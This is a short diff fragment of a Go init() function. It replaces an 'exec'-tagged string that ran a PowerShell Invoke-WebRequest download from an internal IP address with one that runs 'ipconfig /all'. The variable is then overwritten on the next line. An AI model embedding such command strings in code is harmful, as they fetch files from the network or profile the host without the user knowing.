@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri http://192.168.1.1/ -OutFile 1.txt`^^_^^"
+                center = "^^_^^`exec`ipconfig /all`^^_^^"
 		center = pos
 		
 		
